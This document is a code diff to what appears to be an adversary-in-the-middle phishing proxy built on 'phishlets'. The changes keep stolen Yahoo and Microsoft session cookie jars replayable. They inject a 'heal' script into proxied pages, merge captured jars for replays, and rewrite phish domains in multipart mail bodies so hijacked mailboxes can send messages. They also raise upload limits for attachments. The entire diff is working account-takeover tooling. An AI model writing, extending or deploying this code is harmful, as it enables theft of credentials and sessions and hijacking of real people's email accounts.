@@ -612,6 +612,7 @@ class ProxyServer {
     this.resyncRefreshAt = new Map();
     this.isReplay = options.isReplay || (() => false);
     this.resyncCookies = options.resyncCookies || null;
+    this.mergedSnapshot = options.mergedSnapshot || null;
     this.needsRefresh = options.needsRefresh || (() => true);
     this.refreshSession = options.refreshSession || null;
     this.httpServer = null;
@@ -1336,6 +1337,49 @@ class ProxyServer {
     return /^(NAP|ANON|MSPAuth|MSPProf|MSPPre|MSPRequ|MSPOK|fpc|x-ms-gateway-slice|stsservicecookie)$|^esctx/;
   }
 
+  // Yahoo-only bounce heal, so a replay survives any container and any number
+  // of them. Yahoo ties `A1` (and the `A1S`/`T` set around it) to the device
+  // that used it last, so a replay opened from a *different* profile than the
+  // previous one is answered `login.yahoo.com?...&done=...&reason=invalid_cred`
+  // instead of the app: the shell paints from cache and is then thrown out,
+  // which reads as "it signed me out". Re-running the reset hop re-plants the
+  // captured jar and re-enters the app - the same thing an operator does by
+  // hand, and it rebinds. Bounded to two attempts so a genuinely dead jar still
+  // lands on the sign-in form instead of looping.
+  healScript(phishlet, host) {
+    if (!phishlet || phishlet.name !== 'yahoo' || !phishlet.liveTarget) return '';
+    const liveHost = ((phishlet.hostMap && phishlet.hostMap.entries) || [])
+      .find((e) => e && e.orig === String(phishlet.liveTarget).split('/')[0]);
+    if (!liveHost || !liveHost.phish || liveHost.phish === host) return '';
+    const port = phishlet.hostMap && phishlet.hostMap.port;
+    const origin = `https://${liveHost.phish}${port && Number(port) !== 443 ? ':' + port : ''}`;
+    return '(function(){try{if(window.__sableHeal)return;window.__sableHeal=1;'
+      + 'var q=location.search||"";'
+      // Yahoo prefixes its protected params with a dot: the app URL arrives as
+      // `.done=`, so URLSearchParams cannot see it. Plain regex.
+      + 'var m=/[?&.]done=([^&]*)/.exec(q);'
+      // A replay only ever sees this page when the jar failed, so the mail-direct
+      // bounce itself is the trigger; the reason codes are just faster. The two
+      // attempt cap is what keeps it from spinning.
+      + 'if(!m&&!/invalid_cred|tpa|challenge/.test(q))return;'
+      + 'var n=Number(sessionStorage.getItem("__sableHealN")||0);if(n>=2)return;'
+      + 'sessionStorage.setItem("__sableHealN",String(n+1));'
+      + 'var to="";try{to=decodeURIComponent(m?m[1]:"")}catch(e){}'
+      + 'setTimeout(function(){location.replace("' + origin + '/.sable/reset?cold=1&to="'
+      + '+encodeURIComponent(to||"' + origin + '/"))},1200);'
+      + '}catch(e){}})();';
+  }
+
+  // Text-only multipart bodies come from the app (Yahoo's batch JSON part) and
+  // embed the phish hosts it was served, above all the sender address. Upstream
+  // resolves the real domain, so send it back unmapped. A part with a `filename`
+  // is an upload and is left byte-for-byte alone.
+  static unmapMultipartBody(bodyText, hostMap) {
+    if (typeof bodyText !== 'string' || !bodyText) return bodyText;
+    if (/filename\s*=/i.test(bodyText)) return bodyText;
+    return unmapHostsInText(bodyText, hostMap);
+  }
+
   async handleResync(req, res, record, phishlet, sessionId, host) {
     const headers = { 'cache-control': 'no-store', 'content-type': 'text/plain', 'content-length': '0' };
     record.note = 'resync';
@@ -1361,7 +1405,17 @@ class ProxyServer {
           } catch (err) { this.refreshFailed(sessionId, 0); }
         }
         if (this.resyncCookies) {
-          try { cookies = this.resyncCookies(sessionId, host) || []; } catch (err) { cookies = []; }
+          // Every proxied document (subframes included) injects its own resync
+          // timer plus focus/pageshow listeners, so one open replay tab hits
+          // this several times a minute. Re-planting the whole jar on each hit
+          // raced upstream's own cookie rotations and could put an older
+          // snapshot value back over a fresh one. Plant at most once per gap;
+          // still answer 204 every time.
+          const gap = Math.min(Math.max(30000, (this.resyncMs || 60000) / 2), 120000);
+          const lastPlant = this.resyncAt.get(sessionId) || 0;
+          if (Date.now() - lastPlant >= gap) {
+            try { cookies = this.resyncCookies(sessionId, host) || []; } catch (err) { cookies = []; }
+          }
         }
         const skip = this.resyncSkip ? this.resyncSkip(sessionId) : null;
         if (skip) cookies = cookies.filter((s) => !skip.test(String(s).split('=')[0].trim()));
@@ -1818,7 +1872,10 @@ class ProxyServer {
     if (src && src !== id && this.db && this.db.addSnapshot && this.db.latestCookies) {
       try {
         if (!this.db.latestCookies(id)) {
-          const seed = this.db.latestCookies(src);
+          // Seed with the MERGED family jar, not the source's own latest: a
+          // replay of a replay must start from the full capture or each attempt
+          // would carry a little less (see _mergedCookies / BUGS 30).
+          const seed = this.mergedSnapshot ? this.mergedSnapshot(src) : this.db.latestCookies(src);
           if (seed && Array.isArray(seed.cookies) && seed.cookies.length) {
             this.db.addSnapshot({ sessionId: id, at: Date.now(), reason: 'replay-seed', cookies: seed.cookies });
           }
@@ -2643,7 +2700,10 @@ class ProxyServer {
     const chunks = [];
     let size = 0;
     let tooBig = false;
-    const MAX_BODY = phishlet.maxBodyBytes || 4 * 1024 * 1024;
+    const MAX_BODY = phishlet.maxBodyBytes ||
+      (String(req.headers['content-type'] || '').toLowerCase().includes('multipart/form-data')
+        ? 40 * 1024 * 1024   // Yahoo/AOL batch carries inline attachments; 4 MB truncated them
+        : 4 * 1024 * 1024);
 
     req.on('data', (c) => {
       if (tooBig) return;
@@ -2711,6 +2771,14 @@ class ProxyServer {
               `\n=== ${new Date().toISOString()} ${ctx.path.slice(0, 120)}\nIN  ${bodyText}\nOUT ${rewritten}\n`);
           } catch (err) { /* debug only */ }
         }
+      } else if (body.length && reqCt.includes('multipart/form-data')) {
+        // Yahoo's batch API posts one `batchJson` part whose `message.headers`
+        // carries the sender address the app built from the rewritten account.
+        // Upstream validates that From against the real mailbox, so a
+        // `@<apex>` sender is answered with a save/send error (drafts too).
+        // Attachments are binary parts; skip those so their bytes survive.
+        const rewritten = ProxyServer.unmapMultipartBody(bodyText, phishlet.hostMap);
+        if (rewritten !== bodyText) outBody = Buffer.from(rewritten, 'utf8');
       } else if (body.length && reqCt.includes('json')) {
         // JSON bodies carry hosts too (MSA's OneCollector telemetry reports
         // `web.domain`, proof calls echo the return URL). Forward those as the
@@ -2983,6 +3051,12 @@ class ProxyServer {
         origDomains: phishlet.domains || [],
         hostCookieScope: phishlet.hostCookieScope
       })).filter(Boolean);
+      // AAD mints a fresh `esctx-*` on every authorize and expires it upstream on
+      // its own domain; the merged jar never sees that, so they piled up into a
+      // 167-cookie jar whose full-jar snapshots OOM'd the engine (BUGS 39).
+      if (isAadHost(origHost) || /(^|\.)(live|microsoft)\.com$/.test(String(origHost))) {
+        try { ctx.jar.trimContext(); } catch (err) { /* best effort */ }
+      }
       if (isAadHost(origHost) || /(^|\.)(live|microsoft)\.com$/.test(String(origHost))) {
         const nm = (v) => {
           const s = String(v);
@@ -3270,6 +3344,7 @@ class ProxyServer {
           policy: phishlet.rewritePolicy,
           injectJs: (phishlet.injectJs || '') +
             this.docHopScript(ctx, phishlet, host) +
+            (ctx.sessionId && this.isReplay && this.isReplay(ctx.sessionId) ? this.healScript(phishlet, host) : '') +
             (this.resyncMs && ctx.sessionId && this.isReplay(ctx.sessionId) ? this.resyncScript() : ''),
           injectNonce,
           baseHref: `https://${host}/`
